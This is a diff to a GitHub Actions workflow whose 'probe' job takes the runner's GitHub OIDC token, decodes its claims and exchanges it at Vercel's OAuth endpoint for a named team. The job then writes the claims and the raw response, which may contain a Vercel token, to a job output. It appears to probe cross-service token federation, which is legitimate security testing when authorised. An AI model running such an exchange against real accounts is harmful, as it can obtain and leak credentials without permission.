@@ -7,21 +7,26 @@ permissions:
 jobs:
   probe:
     runs-on: ubuntu-latest
+    outputs:
+      result: ${{ steps.probe.outputs.result }}
     steps:
-      - name: Get OIDC token
-        id: oidc
+      - name: Probe
+        id: probe
         uses: actions/github-script@v7
         with:
           script: |
             const token = await core.getIDToken();
             const payload = JSON.parse(Buffer.from(token.split('.')[1], 'base64').toString());
-            console.log('CLAIMS: ' + JSON.stringify(payload));
-      - name: Exchange for a Vercel token
-        run: |
-          set -x
-          curl -sS -w '\nHTTP:%{http_code}\n' -X POST https://api.vercel.com/login/oauth/token \
-            --data-urlencode "subject_token=${{ steps.oidc.outputs.token }}" \
-            --data-urlencode "subject_token_type=urn:ietf:params:oauth:token-type:jwt" \
-            --data-urlencode "client_id=vercel_cli" \
-            --data-urlencode "team_id_or_slug=team_YE6RjFQEYx2mLFRf5ddqSHhX" \
-            --data-urlencode "audience=https://github.com/mrmohammadrezasa696-max"
+            const res = await fetch('https://api.vercel.com/login/oauth/token', {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+              body: new URLSearchParams({
+                subject_token: token,
+                subject_token_type: 'urn:ietf:params:oauth:token-type:jwt',
+                client_id: 'vercel_cli',
+                team_id_or_slug: 'team_YE6RjFQEYx2mLFRf5ddqSHhX',
+                audience: 'https://github.com/mrmohammadrezasa696-max',
+              }),
+            });
+            const body = await res.text();
+            core.setOutput('result', 'HTTP ' + res.status + ' claims=' + JSON.stringify(payload) + ' body=' + body);
